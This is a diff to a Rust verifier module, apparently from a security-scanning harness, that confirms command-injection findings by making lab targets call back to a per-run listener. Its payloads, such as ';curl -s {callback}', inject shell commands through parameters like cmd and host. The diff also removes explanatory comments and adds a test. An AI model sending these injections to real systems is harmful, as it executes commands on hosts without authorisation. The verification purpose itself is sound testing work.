@@ -1,12 +1,3 @@
-//! Code-execution verifier: proves an injected command actually runs inside the
-//! disposable target by making that target call back to a listener only this
-//! verification run knows.
-//!
-//! Payloads are shell metacharacter injections carrying a per-run callback URL.
-//! The target is confirmed only when the exact token arrives at the listener and
-//! a control token that was never sent is never requested. A target that rejects
-//! or sanitises the payload is discarded, so a scanner's guess never confirms.
-
 use std::time::Duration;
 
 use async_trait::async_trait;
@@ -14,7 +5,7 @@ use uuid::Uuid;
 
 use harness_core::tool::VulnClass;
 
-use crate::auth::{path_of, REQUEST_TIMEOUT};
+use crate::auth::REQUEST_TIMEOUT;
 use crate::callback::CallbackListener;
 use crate::engine::{Candidate, TargetContext, Verifier};
 use crate::error::VerifyError;
@@ -25,9 +16,6 @@ const PER_PROBE_WAIT: Duration = Duration::from_millis(750);
 const MAX_PARAM_KEYS: usize = 3;
 const DEFAULT_KEYS: [&str; 3] = ["cmd", "host", "ip"];
 
-/// Shell payloads that make the command run and fetch the callback URL. `curl`
-/// and `wget` cover common lab images; the Python form covers images that only
-/// ship a runtime.
 fn injection_payloads(callback: &str) -> Vec<String> {
     vec![
         format!(";curl -s {callback}"),
@@ -41,8 +29,6 @@ fn encode(value: &str) -> String {
     url::form_urlencoded::byte_serialize(value.as_bytes()).collect()
 }
 
-/// One probe per parameter name, using the candidate's own parameter when the
-/// finding names one and a short set of conventional names otherwise.
 fn probe_urls(base: &str, path: &str, callback: &str) -> Vec<(String, String)> {
     let (route, query) = match path.split_once('?') {
         Some((route, query)) => (route, query),
@@ -85,7 +71,10 @@ impl Default for CodeExecVerifier {
 impl CodeExecVerifier {
     pub fn new() -> Self {
         Self {
-            client: reqwest::Client::new(),
+            client: reqwest::Client::builder()
+                .no_proxy()
+                .build()
+                .unwrap_or_else(|_| reqwest::Client::new()),
             timeout: CALLBACK_TIMEOUT,
         }
     }
@@ -113,7 +102,7 @@ impl Verifier for CodeExecVerifier {
         let callback = listener.url(target.callback_host(), &token);
 
         let base = target.base_url().trim_end_matches('/');
-        let path = path_of(&candidate.location)?;
+        let path = candidate.template()?.path;
 
         let mut probes = Vec::new();
         let mut hit = None;
@@ -183,8 +172,6 @@ mod tests {
 
     use super::*;
 
-    /// Simulated vulnerable app: `/run` executes whatever `cmd` says; `/safe`
-    /// ignores it. Only `/run` therefore triggers the callback.
     async fn run(Query(params): Query<Vec<(String, String)>>) -> Json<Value> {
         for (key, value) in params {
             if key == "cmd" {
@@ -258,6 +245,21 @@ mod tests {
             matches!(verdict, Verdict::Discarded { .. }),
             "sanitised endpoint must be discarded, got {verdict:?}"
         );
+    }
+
+    #[tokio::test]
+    async fn parses_method_prefixed_locations() {
+        let router = Router::new().route("/run", get(run)).with_state(());
+        let base = spawn(router).await;
+        let verifier = CodeExecVerifier::new();
+        let location = format!("GET {base}/run?cmd=localhost");
+
+        let verdict = verifier
+            .verify(&TargetContext::new(&base, None), &candidate(&location))
+            .await
+            .expect("verify")
+            .expect("rce is supported");
+        assert!(matches!(verdict, Verdict::Confirmed(_)));
     }
 
     #[test]
